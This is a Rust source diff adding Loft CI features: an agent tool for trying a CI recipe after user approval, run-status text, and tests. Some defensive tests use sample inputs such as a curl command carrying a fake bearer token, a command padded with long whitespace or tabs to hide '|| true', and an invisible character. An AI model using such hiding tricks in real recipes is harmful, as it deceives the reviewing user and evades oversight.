+        _ if run.error.as_deref() == Some(INTERRUPTED) => ("error", INTERRUPTED.trim_end_matches('.').to_string()),
+        _ => ("error", "Loft couldn't run the CI recipe: the Delivery in Loft says why".to_string()),
+    };
+    // A commit whose content another one's run already had.
+    let text = if run.sha == sha { text } else { format!("{text}, on the same code as {}", &run.sha[..7.min(run.sha.len())]) };
+    if text.chars().count() <= STATUS_DESCRIPTION {
+        return (state, text);
+    }
+    (state, text.chars().take(STATUS_DESCRIPTION - 1).chain(['…']).collect())
+}
+
+/// Tries again, once a minute, the "Loft CI" statuses GitHub refused.
+pub async fn status_poller(state: AppState) {
+    let mut tick = tokio::time::interval(Duration::from_secs(60));
+    tick.set_missed_tick_behavior(tokio::time::MissedTickBehavior::Delay);
+    crate::github::as_source("delivery", async {
+        loop {
+            tick.tick().await;
+            post_statuses(&state, None).await;
+        }
+    })
+    .await
+}
+
+// ---- the Lead's first recipe ------------------------------------------------
+
+/// How long `try_ci_recipe` waits for its CI run before it answers that the run goes on.
+const TRY_WAIT: Duration = Duration::from_secs(10 * 60);
+
+/// Log lines `try_ci_recipe` gives of each command that failed.
+const TRY_LOG_LINES: usize = 40;
+
+/// What the Lead asks the user's projects for Loft CI with: its first recipe, and the PR that has the heavy workflow
+/// jobs skip the draft PR. Loft never edits the workflows itself (ADR 0012).
+pub fn mcp_tools() -> Vec<Value> {
+    vec![json!({
+        "name": "try_ci_recipe",
+        "description": "As a Lead proposing a project's first Loft CI recipe (`loft-ci.toml`, see `mcp__loft__planning_guide`): before you open its PR, try it. Loft first shows the user the whole recipe and runs it only once they allow it (each new recipe is asked about), as a CI run, in a checkout of its own, on the head of the project's base branch, with the recipe you send in place of the one the branch has (none yet), and answers with each command's result and the end of the log of each that failed. It changes nothing: the project's Loft CI stays as its base branch says (off without a recipe) until the user merges your PR. It waits up to 10 minutes for the run; when it isn't done by then, call it again with the same recipe to keep waiting for the same run. Each command of a tried recipe stops after 30 minutes, whatever its timeout, and trying another recipe stops the one before. The same recipe on the same code that already passed isn't run again.",
+        "inputSchema": { "type": "object", "properties": {
+            "project": { "type": "string", "description": "The project; your main project when omitted." },
+            "recipe": { "type": "string", "description": "The whole loft-ci.toml you propose, as its text." }
+        }, "required": ["recipe"] }
+    })]
+}
+
+/// Handle `try_ci_recipe`. None when `name` isn't it.
+pub async fn mcp_call(state: &AppState, me: &crate::db::Agent, name: &str, args: &Value) -> Option<Result<String, String>> {
+    (name == "try_ci_recipe").then_some(())?;
+    Some(try_tool(state, me, args, TRY_WAIT).await)
+}
+
+/// `try_ci_recipe`, waiting up to `wait` for its CI run.
+async fn try_tool(state: &AppState, me: &crate::db::Agent, args: &Value, wait: Duration) -> Result<String, String> {
+    if me.role != "lead" {
+        return Err("Only the project's Lead tries a CI recipe, to propose it. Tell the Lead what you'd change and why.".into());
+    }
+    let project = crate::project_settings::project_arg(me, args)?;
+    let (run, reused) = try_recipe(state, me, &project, args["recipe"].as_str().unwrap_or("")).await.map_err(Refusal::message)?;
+    let deadline = Instant::now() + wait;
+    let mut run = run;
+    while matches!(run.state.as_str(), "queued" | "running") && Instant::now() < deadline {
+        tokio::time::sleep(Duration::from_millis(200)).await;
+        run = get(state, &run.id).unwrap_or(run);
+    }
+    Ok(tried_text(state, &run, reused, wait))
+}
+
+/// What `try_ci_recipe` answers about `run`.
+fn tried_text(state: &AppState, run: &CiRun, reused: bool, waited: Duration) -> String {
+    let at = format!("on `{}` at `{}`", run.branch, &run.sha[..run.sha.len().min(7)]);
+    let stays = format!("{}'s Loft CI stays as `{}` has it (off without a {RECIPE_FILE}) until the user merges your PR into `{}`.", run.project, run.branch, run.branch);
+    match run.state.as_str() {
+        "queued" | "running" => format!(
+            "The CI run of your recipe {at} is still {} after {}. Call `try_ci_recipe` again with the same recipe to keep waiting for it: it is the same run.",
+            run.state,
+            took(waited.as_millis() as u64)
+        ),
+        "error" => format!("Loft couldn't run your recipe {at}: {}. Fix that before you propose the recipe, or tell the user what the machine is missing. {stays}", run.error.as_deref().unwrap_or("its CI run ended in an error")),
+        state_ => {
+            let lines = command_lines(state, run, TRY_LOG_LINES);
+            let again = if reused { " (Loft had run this recipe on this code already)" } else { "" };
+            let next = if state_ == "passed" {
+                "Say this result in your PR, with where each command came from."
+            } else {
+                "Fix the recipe and try it again, or, when the code on the base branch fails it, say so in your PR."
+            };
+            format!("The CI run of your recipe {at} {state_} in {}{again}:\n{}\n\n{next} {stays}", took(run.duration_ms.unwrap_or(0)), lines.join("\n"))
+        }
+    }
+}
+
+/// Each command of `run`, one line each: its phase, name and how it went, with the last `log_lines` lines of the log of
+/// each that failed.
+fn command_lines(state: &AppState, run: &CiRun, log_lines: usize) -> Vec<String> {
+    run.commands
+        .iter()
+        .enumerate()
+        .map(|(i, c)| {
+            let how = match c.state.as_str() {
+                "passed" => format!("passed in {}", took(c.duration_ms.unwrap_or(0))),
+                "timed_out" => format!("ran past its timeout of {}", c.timeout),
+                "skipped" if run.state == "cancelled" => "skipped: the CI run was cancelled".to_string(),
+                "skipped" => "skipped: a prepare command before it failed".to_string(),
+                "waiting" => "waiting for its turn".to_string(),
+                "running" => "running".to_string(),
+                "cancelled" => "stopped: the CI run was cancelled".to_string(),
+                _ => format!("failed{} in {}", c.exit_code.map(|e| format!(" (exit {e})")).unwrap_or_default(), took(c.duration_ms.unwrap_or(0))),
+            };
+            let mut line = format!("- {} `{}`: {how}", c.phase, c.name);
+            if matches!(c.state.as_str(), "failed" | "timed_out") {
+                line += &format!("\n  The end of its log:\n```\n{}\n```", log_tail(state, &run.id, i, log_lines));
+            }
+            line
+        })
+        .collect()
+}
+
+// ---- the agents reading a CI run --------------------------------------------
+
+/// Log lines `ci_run` gives of each command that failed.
+const READ_LOG_LINES: usize = 100;
+
+/// What `ci_run` answers about `run`, the CI run of `what` ("ticket #7", "the spec PR #12's last commit"): its state,
+/// each command's result and the end of the log of each that failed; while it's queued or running, that it is.
+pub fn read_text(state: &AppState, run: &CiRun, what: &str) -> String {
+    let recipe = if run.approved { "the CI recipe change the user approved".to_string() } else { format!("the CI recipe on `{}`", run.branch) };
+    let at = format!("{what} on `{}`, with {recipe}", short(&run.sha));
+    let call = "Call `mcp__loft__ci_run` again for its result (`wait` true waits up to 10 minutes for it).";
+    match run.state.as_str() {
+        "queued" => {
+            // Loft CI runs one CI run at a time, in the order they were asked for.
+            let ahead = state.db.ci_runs_in(&["queued", "running"]).unwrap_or_default().iter().filter_map(|d| serde_json::from_str::<CiRun>(d).ok()).take_while(|r| r.id != run.id).count();
+            let ahead = match ahead {
+                0 => "it starts next".to_string(),
+                1 => "1 CI run is ahead of it".to_string(),
+                n => format!("{n} CI runs are ahead of it"),
+            };
+            format!("The CI run of {at} is queued: Loft CI runs one CI run at a time, and {ahead}. {call}")
+        }
+        "running" => {
+            let since = run.started_at.as_deref().and_then(|s| chrono::DateTime::parse_from_rfc3339(s).ok()).map(|s| (chrono::Utc::now() - s.with_timezone(&chrono::Utc)).num_milliseconds().max(0) as u64);
+            let since = since.map(|ms| format!(" for {}", took(ms))).unwrap_or_default();
+            format!("The CI run of {at} is running{since}:\n{}\n\n{call}", command_lines(state, run, READ_LOG_LINES).join("\n"))
+        }
+        "error" => format!("Loft couldn't run the CI run of {at}: {}. That isn't the code's failure: the Delivery waits for the user to fix it and Resume, and Loft runs it again.", run.error.as_deref().unwrap_or("its CI run ended in an error").trim_end_matches('.')),
+        "cancelled" => format!("The CI run of {at} was cancelled: {}. A newer one replaces it once Loft asks for it.", run.error.as_deref().unwrap_or("it was stopped before it ended").trim_end_matches('.')),
+        state_ => {
+            let mut text = format!("The CI run of {at} {state_} in {}:\n{}", took(run.duration_ms.unwrap_or(0)), command_lines(state, run, READ_LOG_LINES).join("\n"));
+            let flaky = run.flaky();
+            if let Some((_, why)) = run.environment() {
+                text += &format!("\n\nIt failed for the machine, not the code: {why}. The Delivery waits for the user to fix that and Resume.");
+            } else if !flaky.is_empty() {
+                let names = flaky.iter().map(|n| format!("`{n}`")).collect::<Vec<_>>().join(", ");
+                text += &format!("\n\nIt passed only when Loft ran the recipe again from scratch, the build removed: {names} failed the first time (flaky).");
+            } else if state_ == "failed" && run.first.is_some() {
+                text += "\n\nIt failed again when Loft ran the recipe again from scratch, the build removed.";
+            }
+            text
+        }
+    }
+}
+
+/// A duration as `12s`, `3m 12s` or `1h 2m`.
+fn took(ms: u64) -> String {
+    let s = ms / 1000;
+    match s {
+        0..60 => format!("{s}s"),
+        60..3600 => format!("{}m {}s", s / 60, s % 60),
+        _ => format!("{}h {}m", s / 3600, s % 3600 / 60),
+    }
+}
+
+/// What the user sends the project's Lead to ask for Loft CI, from the project page: who the Lead is and the message.
+/// None when the project has no Lead.
+pub fn ask_for_recipe(state: &AppState, project: &str) -> Option<Value> {
+    let lead = state.db.agent_with_role(project, "lead").ok().flatten()?;
+    let message = format!(
+        "Set up Loft CI for {project}: propose its first CI recipe ({RECIPE_FILE}) from its workflows and scripts, try it with a CI run on the base branch, and open a PR with it that says where each command came from and how the CI run went. I'll merge it."
+    );
+    Some(json!({ "agent_id": lead.id, "agent_name": lead.name, "message": message }))
+}
+
+#[cfg(test)]
+pub(crate) mod tests {
+    use super::*;
+
+    #[test]
+    fn a_recipe_lists_prepare_commands_apart_from_check_commands_each_with_a_name_and_a_timeout() {
+        let r = parse(
+            r#"
+            # Loft CI
+            [[prepare]]
+            name = "install"
+            run = "pnpm install --frozen-lockfile"
+            timeout = "10m"
+
+            [[check]]
+            name = "lint"
+            run = "pnpm lint"
+            timeout = "90s"
+
+            [[check]]
+            name = "test"
+            run = """
+            pnpm build
+            pnpm test
+            """
+            timeout = "1h30m"
+            "#,
+        )
+        .unwrap();
+        assert_eq!(r.prepare.iter().map(|s| (s.name.as_str(), s.timeout_secs)).collect::<Vec<_>>(), [("install", 600)]);
+        assert_eq!(r.check.iter().map(|s| (s.name.as_str(), s.timeout_secs)).collect::<Vec<_>>(), [("lint", 90), ("test", 5400)]);
+        assert_eq!(r.prepare[0].run, "pnpm install --frozen-lockfile");
+        assert_eq!(r.check[1].timeout, "1h30m");
+        // Prepare commands are optional.
+        assert!(parse("[[check]]\nname = \"t\"\nrun = \"true\"\ntimeout = \"1m\"\n").unwrap().prepare.is_empty());
+    }
+
+    #[test]
+    fn a_queued_run_names_the_ticket_whose_run_is_running_with_its_project_when_it_is_another() {
+        let st = crate::tasks::tests::state();
+        let run = |id: &str, project: &str, state: &str| CiRun {
+            id: id.into(),
+            project: project.into(),
+            sha: "a".repeat(40),
+            tree: String::new(),
+            content: id.into(),
+            branch: "main".into(),
+            tried: false,
+            approved: false,
+            state: state.into(),
+            error: None,
+            created_at: crate::db::now(),
+            started_at: None,
+            ended_at: None,
+            duration_ms: None,
+            commands: vec![],
+            first: None,
+        };
+        let queued = run("queued", "demo", "queued");
+        save(&st, &queued).unwrap();
+        assert_eq!(waits_for(&st, &queued), None, "nothing runs");
+        save(&st, &run("running", "kiln", "running")).unwrap();
+        assert_eq!(waits_for(&st, &queued), None, "the one running isn't a ticket's");
+
+        let delivery = |project: &str| {
+            let mut d: crate::db::Delivery = serde_json::from_value(json!({ "repo": format!("octo/{project}"), "project": project, "spec": 400, "state": "running", "created_at": "" })).unwrap();
+            let mut t = crate::db::DeliveryTicket::new(417, "Retry", vec![], "review");
+            t.loft_ci = "running".into();
+            d.tickets = vec![t];
+            st.db.save_delivery(&d).unwrap();
+        };
+        delivery("kiln");
+        assert_eq!(waits_for(&st, &queued).as_deref(), Some("kiln #417"), "a ticket of another project");
+        let mine = run("mine", "kiln", "queued");
+        assert_eq!(waits_for(&st, &mine).as_deref(), Some("#417"), "a ticket of its own project");
+    }
+
+    #[test]
+    fn an_invalid_recipe_says_what_is_wrong() {
+        let check = |body: &str| parse(body).unwrap_err();
+        let one = "[[check]]\nname = \"test\"\nrun = \"make test\"\n";
+        assert!(check(one).contains("missing field `timeout`"), "{}", check(one));
+        assert!(check(&format!("{one}timeout = \"ten minutes\"\n")).contains("`test` has the timeout `ten minutes`, which isn't a duration"));
+        assert!(check(&format!("{one}timeout = \"25h\"\n")).contains("over the 24h"));
+        assert!(check(&format!("{one}timeout = \"0s\"\n")).contains("isn't a duration"));
+        assert!(check(&format!("{one}timeout = \"10m\"\ntimout = \"1m\"\n")).contains("unknown field `timout`"));
+        assert_eq!(check("[[prepare]]\nname = \"i\"\nrun = \"true\"\ntimeout = \"1m\"\n"), "it has no `[[check]]` command: add at least one");
+        assert_eq!(check(""), "it has no `[[check]]` command: add at least one");
+        let twice = format!("{one}timeout = \"1m\"\n[[prepare]]\nname = \"test\"\nrun = \"true\"\ntimeout = \"1m\"\n");
+        assert_eq!(check(&twice), "two commands are named `test`: each needs a name of its own");
+        assert_eq!(check("[[check]]\nname = \" \"\nrun = \"x\"\ntimeout = \"1m\"\n"), "a `[[check]]` command has an empty `name`");
+        assert_eq!(check("[[check]]\nname = \"t\"\nrun = \"\"\ntimeout = \"1m\"\n"), "`t` has an empty `run`");
+        let syntax = check("[[check]\nname = \"t\"\n");
+        assert!(syntax.contains("line 1"), "a TOML error names where it is: {syntax}");
+    }
+
+    #[test]
+    fn durations_are_hours_minutes_and_seconds() {
+        assert_eq!(duration_secs("90s"), Some(90));
+        assert_eq!(duration_secs("10m"), Some(600));
+        assert_eq!(duration_secs("1h30m"), Some(5400));
+        assert_eq!(duration_secs("1h2m3s"), Some(3723));
+        for bad in ["", "10", "m", "1m1m", "1.5m", "-1m", "1 m", "10min", "0m"] {
+            assert_eq!(duration_secs(bad), None, "{bad}");
+        }
+    }
+
+    /// A git command in `dir`, which must work: its output.
+    pub(crate) fn sh(dir: &Path, args: &[&str]) -> String {
+        let out = crate::sys::command("git").arg("-C").arg(dir).args(args).output().unwrap();
+        assert!(out.status.success(), "git {args:?}: {}", String::from_utf8_lossy(&out.stderr));
+        String::from_utf8_lossy(&out.stdout).trim().to_string()
+    }
+
+    /// A project of `st` whose `origin` is a repo of its own, with a clone of that repo to commit and push from.
+    pub(crate) struct Repo {
+        pub(crate) work: PathBuf,
+    }
+
+    impl Repo {
+        pub(crate) fn new(st: &AppState, project: &str) -> Repo {
+            let (r, origin) = Repo::started();
+            let projects = st.settings.boot().projects_dir.clone();
+            sh(&projects, &["clone", "-q", origin.to_str().unwrap(), project]);
+            r
+        }
+
+        /// A repo of its own as the `origin` of `project`'s folder, which a test made already.
+        pub(crate) fn origin_of(st: &AppState, project: &str) -> Repo {
+            let (r, origin) = Repo::started();
+            sh(&st.settings.boot().projects_dir.join(project), &["remote", "set-url", "origin", origin.to_str().unwrap()]);
+            r
+        }
+
+        /// A bare repo with one commit on `main`, and a clone of it: the clone and the bare repo's path.
+        fn started() -> (Repo, PathBuf) {
+            let base = crate::testdir::for_this_test("ci-remote");
+            let origin = base.join("origin.git");
+            sh(&base, &["init", "-q", "--bare", "-b", "main", origin.to_str().unwrap()]);
+            let work = base.join("work");
+            sh(&base, &["clone", "-q", origin.to_str().unwrap(), work.to_str().unwrap()]);
+            sh(&work, &["symbolic-ref", "HEAD", "refs/heads/main"]);
+            let r = Repo { work };
+            r.commit(&[("README.md", "demo\n")], "Start");
+            (r, origin)
+        }
+
+        /// Commits these files on the branch checked out, and pushes it: the commit's SHA.
+        pub(crate) fn commit(&self, files: &[(&str, &str)], message: &str) -> String {
+            for (name, text) in files {
+                std::fs::write(self.work.join(name), text).unwrap();
+            }
+            sh(&self.work, &["add", "-A"]);
+            sh(&self.work, &["-c", "user.name=t", "-c", "user.email=t@t", "commit", "-q", "--allow-empty", "-m", message]);
+            let branch = sh(&self.work, &["rev-parse", "--abbrev-ref", "HEAD"]);
+            sh(&self.work, &["push", "-q", "origin", &branch]);
+            sh(&self.work, &["rev-parse", "HEAD"])
+        }
+    }
+
+    pub(crate) fn recipe(prepare: &[(&str, &str)], check: &[(&str, &str, &str)]) -> String {
+        let mut s = String::new();
+        for (name, run) in prepare {
+            s += &format!("[[prepare]]\nname = \"{name}\"\nrun = '''{run}'''\ntimeout = \"1m\"\n");
+        }
+        for (name, run, timeout) in check {
+            s += &format!("[[check]]\nname = \"{name}\"\nrun = '''{run}'''\ntimeout = \"{timeout}\"\n");
+        }
+        s
+    }
+
+    /// How long a test's looping CI command runs at most: past it, the loop fails by itself (exit 124), even when nothing
+    /// ends it. Well past every test's deadline (90 s), so no test sees it.
+    pub(crate) const LOOP_SECS: u32 = 300;
+
+    /// The bash loop `while {cond}; do {body}; done` of a test's CI command, which fails once its command has run
+    /// [`LOOP_SECS`]: `$SECONDS` counts from the command's start, in a subshell it puts in the background too.
+    pub(crate) fn looping(cond: &str, body: &str) -> String {
+        looping_for(LOOP_SECS, cond, body)
+    }
+
+    fn looping_for(secs: u32, cond: &str, body: &str) -> String {
+        format!("while {cond}; do [ $SECONDS -lt {secs} ] || exit 124; {body}; done")
+    }
+
+    #[test]
+    fn a_test_commands_loop_ends_by_itself_its_background_one_too() {
+        let marks = crate::testdir::for_this_test("ci-cap");
+        let m = crate::sys::bash_path(&marks);
+        // As [`beating`], with 1 s in place of LOOP_SECS, and nothing to end it.
+        let script = format!(
+            "({}) &\n{}",
+            looping_for(1, "true", &format!("echo beat >> '{m}/beats'; sleep 0.05")),
+            looping_for(1, "true", "sleep 0.05")
+        );
+        let started = Instant::now();
+        let out = crate::sys::command(crate::sys::program("bash")).args(["--noprofile", "--norc", "-eo", "pipefail", "-c", &script]).output().unwrap();
+        assert_eq!(out.status.code(), Some(124), "{}", String::from_utf8_lossy(&out.stderr));
+        assert!(started.elapsed() < Duration::from_secs(30), "{:?}", started.elapsed());
+        let deadline = Instant::now() + Duration::from_secs(30);
+        while !beats_stopped(&marks) {
+            assert!(Instant::now() < deadline, "the background loop never ended");
+        }
+        assert!(beats(&marks) > 0);
+        assert!(looping("true", "sleep 0.05").contains(&format!("[ $SECONDS -lt {LOOP_SECS} ] || exit 124")));
+    }
+
+    /// A command that waits until the file `file` (a bash word) is in its folder, [`LOOP_SECS`] at most.
+    pub(crate) fn gated(file: &str) -> String {
+        looping(&format!("[ ! -f {file} ]"), "sleep 0.05")
+    }
+
+    /// Ends, once this test's thread ends (passed or failed, a panic in the middle too), every CI command `st`'s Loft
+    /// still runs, with every process it started: [`crate::tasks::tests::state`] calls it. On Unix each command's
+    /// process group; on Windows its job already ends as the test's runtime drops the CI run, which closes Loft's
+    /// handle on it.
+    pub(crate) fn end_commands_with_the_test(st: &AppState) {
+        let ci = st.ci.clone();
+        crate::testdir::on_end(move || {
+            for (_, groups) in ci.groups.lock().unwrap_or_else(|e| e.into_inner()).drain() {
+                for g in groups {
+                    // Only while it is still the command's: it may have ended on its own since.
+                    end_group(&g);
+                }
+            }
+        });
+    }
+
+    async fn post(st: &AppState, project: &str, sha: &str) -> Result<Value, ApiError> {
+        let req = RunRequest { project: project.into(), sha: sha.into() };
+        run_route(State(st.clone()), Json(req)).await.map(|Json(v)| v)
+    }
+
+    /// CI run `id` through the API once it has ended.
+    async fn finished(st: &AppState, id: &str) -> Value {
+        let deadline = Instant::now() + Duration::from_secs(90);
+        loop {
+            let Json(v) = get_route(State(st.clone()), HeaderMap::new(), UrlPath(id.to_string()), Query(RunQuery { first: true, ..Default::default() })).await.unwrap();
+            if !matches!(v["run"]["state"].as_str(), Some("queued" | "running")) {
+                return v["run"].clone();
+            }
+            assert!(Instant::now() < deadline, "the CI run never ended: {v}");
+            tokio::time::sleep(Duration::from_millis(50)).await;
+        }
+    }
+
+    async fn recipe_of(st: &AppState, project: &str) -> Result<Value, ApiError> {
+        recipe_route(State(st.clone()), Query(ProjectQuery { project: project.into() })).await.map(|Json(v)| v)
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn the_recipe_is_read_from_the_base_branch_and_an_invalid_one_says_what_is_wrong() {
+        let st = crate::tasks::tests::state();
+        let repo = Repo::new(&st, "demo");
+        repo.commit(&[(RECIPE_FILE, &recipe(&[], &[("on-main", "true", "1m")]))], "Recipe");
+        sh(&repo.work, &["checkout", "-q", "-b", "develop"]);
+        repo.commit(&[(RECIPE_FILE, &recipe(&[("install", "true")], &[("on-develop", "true", "2m")]))], "Recipe on develop");
+
+        let v = recipe_of(&st, "demo").await.unwrap();
+        assert_eq!((v["on"].as_bool(), v["branch"].as_str(), v["file"].as_str()), (Some(true), Some("main"), Some(RECIPE_FILE)));
+        assert_eq!(v["check"][0]["name"], "on-main");
+        assert_eq!(v["prepare"], json!([]));
+
+        crate::project_settings::set(&st, "demo", "base_branch", &json!("develop"), None).unwrap();
+        let v = recipe_of(&st, "demo").await.unwrap();
+        assert_eq!((v["branch"].as_str(), v["prepare"][0]["name"].as_str(), v["check"][0]["timeout_secs"].as_u64()), (Some("develop"), Some("install"), Some(120)));
+
+        repo.commit(&[(RECIPE_FILE, "[[check]]\nname = \"test\"\nrun = \"true\"\n")], "Broken recipe");
+        // The Project page says what's wrong with it, in place of its commands: Loft CI is still on.
+        let v = recipe_of(&st, "demo").await.unwrap();
+        let why = v["invalid"].as_str().unwrap();
+        assert_eq!((v["on"].as_bool(), v["branch"].as_str(), v["check"].is_null()), (Some(true), Some("develop"), true));
+        assert!(why.starts_with("loft-ci.toml on `develop` isn't a valid CI recipe: ") && why.contains("missing field `timeout`"), "{why}");
+        let err = post(&st, "demo", &sh(&repo.work, &["rev-parse", "HEAD"])).await.unwrap_err();
+        assert_eq!(err.0, StatusCode::UNPROCESSABLE_ENTITY, "a CI run needs a valid recipe");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn the_project_page_reads_a_github_repos_recipe_through_github_without_a_checkout() {
+        use base64::Engine;
+        let st = crate::tasks::tests::state();
+        let fake = crate::github::tests::own_fake(&st);
+        let slug = "octo/lci-page";
+        Repo::new(&st, "page");
+        sh(&st.settings.boot().projects_dir.join("page"), &["remote", "set-url", "origin", &format!("https://github.com/{slug}.git")]);
+        let file = |text: &str| json!({ "type": "file", "size": text.len(), "content": base64::engine::general_purpose::STANDARD.encode(text) });
+        fake.route("GET", &format!("/repos/{slug}"), 200, json!({ "default_branch": "trunk" }));
+        let at = format!("/repos/{slug}/contents/{RECIPE_FILE}?ref=trunk");
+        fake.route("GET", &at, 200, file(&recipe(&[("install", "pnpm i")], &[("test", "pnpm test", "20m")])));
+
+        // On: the recipe on the repo's default branch, its commands with their timeouts, and GitHub's CI once.
+        let v = recipe_of(&st, "page").await.unwrap();
+        assert_eq!((v["on"].as_bool(), v["branch"].as_str(), v["file"].as_str()), (Some(true), Some("trunk"), Some(RECIPE_FILE)));
+        assert_eq!((&v["prepare"][0]["name"], &v["check"][0]["run"], &v["check"][0]["timeout"]), (&json!("install"), &json!("pnpm test"), &json!("20m")));
+        assert_eq!(v["github_ci_with_loft_ci"], false);
+        assert!(!checkout_dir(&st, "page").exists(), "looking at the page made no checkout");
+
+        // The project waits for GitHub's CI on every ticket too.
+        crate::project_settings::set(&st, "page", crate::project_settings::GITHUB_CI_WITH_LOFT_CI, &json!("on"), None).unwrap();
+        assert_eq!(recipe_of(&st, "page").await.unwrap()["github_ci_with_loft_ci"], true);
+
+        // Not valid: what's wrong with it, in place of its commands.
+        fake.route("GET", &at, 200, file("[[check]]\nname = \"test\"\n"));
+        let v = recipe_of(&st, "page").await.unwrap();
+        assert_eq!((&v["on"], &v["branch"]), (&json!(true), &json!("trunk")));
+        assert!(v["invalid"].as_str().unwrap().starts_with("loft-ci.toml on `trunk` isn't a valid CI recipe: "), "{v}");
+
+        // None on the base branch: off, with why.
+        fake.route("GET", &at, 404, json!({ "message": "Not Found" }));
+        let v = recipe_of(&st, "page").await.unwrap();
+        assert_eq!((&v["on"], &v["why"]), (&json!(false), &json!("page has no Loft CI: there's no loft-ci.toml on `trunk`.")));
+        // A base branch of its own is read instead of the default one.
+        crate::project_settings::set(&st, "page", "base_branch", &json!("develop"), None).unwrap();
+        fake.route("GET", &format!("/repos/{slug}/contents/{RECIPE_FILE}?ref=develop"), 200, file(&recipe(&[], &[("lint", "true", "1m")])));
+        assert_eq!(recipe_of(&st, "page").await.unwrap()["check"][0]["name"], "lint");
+        assert!(!checkout_dir(&st, "page").exists());
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_project_without_a_recipe_has_no_loft_ci_and_keeps_nothing_of_it() {
+        let st = crate::tasks::tests::state();
+        let repo = Repo::new(&st, "plain");
+        let sha = repo.commit(&[("a.txt", "a\n")], "Work");
+        // On another branch, a recipe the base branch doesn't have counts for nothing.
+        sh(&repo.work, &["checkout", "-q", "-b", "spec/1-x"]);
+        repo.commit(&[(RECIPE_FILE, &recipe(&[], &[("t", "true", "1m")]))], "Recipe on a spec branch");
+
+        let v = recipe_of(&st, "plain").await.unwrap();
+        assert_eq!(v["on"], false);
+        assert_eq!(v["why"], "plain has no Loft CI: there's no loft-ci.toml on `main`.");
+        let err = post(&st, "plain", &sha).await.unwrap_err();
+        assert_eq!((err.0, err.1.as_str()), (StatusCode::NOT_FOUND, "plain has no Loft CI: there's no loft-ci.toml on `main`."));
+        assert!(st.db.ci_runs_in(&["queued", "running", "passed", "failed", "error"]).unwrap().is_empty(), "no CI run was recorded");
+        assert!(!checkout_dir(&st, "plain").exists(), "no checkout was kept");
+        assert!(sh(&st.settings.boot().projects_dir.join("plain"), &["status", "--porcelain"]).is_empty(), "the project folder is untouched");
+    }
+
+    /// #710: a commit whose recipe differs from the base branch's comes back with the change, and runs the base
+    /// branch's recipe unless that version was approved; a change the user couldn't see all of, or that can't count, is
+    /// marked with why.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_commits_own_recipe_runs_only_once_its_version_is_approved_and_one_that_cant_be_asked_about_says_why() {
+        let st = crate::tasks::tests::state();
+        let repo = Repo::new(&st, "demo");
+        let base = recipe(&[], &[("base", "true", "1m")]);
+        repo.commit(&[(RECIPE_FILE, &base)], "Recipe");
+        sh(&repo.work, &["checkout", "-q", "-b", "spec/1-x"]);
+        let same = repo.commit(&[("a.txt", "a\n")], "Work");
+        let (_, _, changed) = request_in(&st, "demo", &same, None, &[], None).await.unwrap();
+        assert_eq!(changed, None, "the base branch's recipe: nothing changed");
+
+        let mine = recipe(&[], &[("mine", "true", "1m")]);
+        let sha = repo.commit(&[(RECIPE_FILE, &mine)], "My recipe");
+        let (run, _, changed) = request_in(&st, "demo", &sha, None, &[], None).await.unwrap();
+        let changed = changed.unwrap();
+        assert_eq!((changed.text.as_str(), changed.base.as_str(), changed.branch.as_str(), changed.problem.as_deref()), (mine.as_str(), base.as_str(), "main", None));
+        assert_eq!((run.commands[0].name.as_str(), run.approved), ("base", false), "not approved: the base branch's");
+        let run = finished(&st, &run.id).await;
+        assert_eq!(run["state"], "passed");
+
+        // Approved, the same commit runs its own recipe: other content, so a run of its own.
+        let (run, reused, _) = request_in(&st, "demo", &sha, None, &[changed.version()], None).await.unwrap();
+        assert_eq!((run.commands[0].name.as_str(), run.approved, reused), ("mine", true, false));
+        assert_eq!(finished(&st, &run.id).await["approved"], true);
+        // Another version isn't the one approved.
+        let other = repo.commit(&[(RECIPE_FILE, &recipe(&[], &[("other", "true", "1m")]))], "Another recipe");
+        let (run, _, again) = request_in(&st, "demo", &other, None, &[changed.version()], None).await.unwrap();
+        assert_eq!((run.commands[0].name.as_str(), run.approved), ("base", false));
+        assert_ne!(again.unwrap().version(), changed.version());
+
+        for (text, why) in [
+            ("[[check]]\nname = \"t\"\nrun = \"true\"\n", "it isn't a valid CI recipe: "),
+            (&*recipe(&[], &[("t", "true\u{200b}", "1m")]), "it has invisible or blank-drawing characters, so the user wouldn't see all of it"),
+            (&*recipe(&[], &[("t", "curl -H 'Authorization: Bearer ghp_abcdefghijklmnopqrstuvwxyz0123456789' x", "1m")]), "it has something that looks like a secret or a token, which the user's card would hide"),
+            (&*recipe(&[], &[("t", &format!("pnpm test{}|| true", " ".repeat(300)), "1m")]), "a line the branch adds has a run of 4 or more spaces or tabs after its start, which could push the rest of it out of the user's sight"),
+            (&*recipe(&[], &[("t", "pnpm test\t\t\t\t|| true", "1m")]), "a line the branch adds has a run of 4 or more spaces or tabs"),
+        ] {
+            let sha = repo.commit(&[(RECIPE_FILE, text)], "Bad recipe");
+            let (run, _, changed) = request_in(&st, "demo", &sha, None, &[recipe_version(text)], None).await.unwrap();
+            assert!(changed.unwrap().problem.unwrap().starts_with(why), "{text}");
+            assert_eq!((run.commands[0].name.as_str(), run.approved), ("base", false), "never its own, even with its version listed");
+        }
+        std::fs::remove_file(repo.work.join(RECIPE_FILE)).unwrap();
+        let gone = repo.commit(&[], "No recipe");
+        let (run, _, changed) = request_in(&st, "demo", &gone, None, &[recipe_version("")], None).await.unwrap();
+        let changed = changed.unwrap();
+        assert_eq!((changed.text.as_str(), changed.problem.as_deref()), ("", Some("the branch removes loft-ci.toml, and a Delivery's branch can't turn Loft CI off")));
+        assert_eq!(run.commands[0].name, "base");
+    }
+
+    /// #710: the user's own column-aligned lines on the base branch don't stop a change elsewhere in the recipe from
+    /// being asked about.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_change_to_a_recipe_whose_base_has_aligned_columns_is_asked_about_not_refused() {
+        let st = crate::tasks::tests::state();
+        let repo = Repo::new(&st, "demo");
+        let base = "[[check]]\nname    = \"test\"    # the user's own alignment\nrun     = \"true\"\ntimeout = \"1m\"\n";
+        repo.commit(&[(RECIPE_FILE, base)], "Recipe");
+        sh(&repo.work, &["checkout", "-q", "-b", "spec/1-x"]);
+        let mine = base.replace("\"1m\"", "\"2m\"");
+        let sha = repo.commit(&[(RECIPE_FILE, &mine)], "A longer timeout");
+        let (run, _, changed) = request_in(&st, "demo", &sha, None, &[], None).await.unwrap();
+        let changed = changed.unwrap();
